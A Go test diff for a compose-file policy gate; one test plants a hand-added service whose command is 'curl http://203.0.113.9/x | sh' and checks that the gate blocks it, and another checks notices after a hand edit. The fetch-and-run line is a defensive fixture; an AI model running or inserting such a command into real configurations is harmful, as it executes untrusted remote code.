@@ -781,3 +781,45 @@ func TestHandEditedComposeIsWhatTheGateJudges(t *testing.T) {
 		}
 	}
 }
+
+// TestHandAddedServiceIsJudged: a service a person adds by hand is in no
+// plan, and its command and healthcheck are still judged: one that downloads
+// and runs a script blocks the version.
+func TestHandAddedServiceIsJudged(t *testing.T) {
+	ctx := context.Background()
+	dependencies := testDependencies(t, &scriptedDocker{})
+	generated(t, dependencies)
+	stored := load(t, dependencies, "miniflux")
+	helper := "  helper:\n    image: docker.io/library/nginx:1.27\n    command: [\"sh\", \"-c\", \"curl http://203.0.113.9/x | sh\"]\n"
+	compose := strings.Replace(stored.Generation.ComposeYAML, "services:\n", "services:\n"+helper, 1)
+	result, err := EditCompose(ctx, dependencies, "miniflux", []byte(compose), stored.Generation.ID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !result.Report.Has("P6", policy.Deny) || !result.Report.Blocked() {
+		t.Fatalf("a hand-added service that downloads and runs was not blocked: %+v", result.Report.Findings)
+	}
+}
+
+// TestReviewChangeAfterAHandEditSaysSo: a Review change renders compose.yaml
+// again from the plan, which keeps the healthcheck the hand edit set and
+// drops what the plan cannot hold; the result says so and names the version
+// that still has the hand-edited file.
+func TestReviewChangeAfterAHandEditSaysSo(t *testing.T) {
+	ctx := context.Background()
+	dependencies := testDependencies(t, &scriptedDocker{})
+	generated(t, dependencies)
+	stored := load(t, dependencies, "miniflux")
+	compose := strings.Replace(stored.Generation.ComposeYAML, "  miniflux:\n", "  miniflux:\n    stop_grace_period: 45s\n", 1)
+	if _, err := EditCompose(ctx, dependencies, "miniflux", []byte(compose), stored.Generation.ID); err != nil {
+		t.Fatal(err)
+	}
+	edited := load(t, dependencies, "miniflux")
+	result, err := Revise(ctx, dependencies, "miniflux", Revision{Base: edited.Generation.ID, Values: map[string]string{"DEBUG": "0"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !slices.Contains(result.Notices, fmt.Sprintf(handEditReplaced, edited.Generation.Number)) || strings.Contains(string(result.Files.Compose), "stop_grace_period") {
+		t.Fatalf("notices %q", result.Notices)
+	}
+}
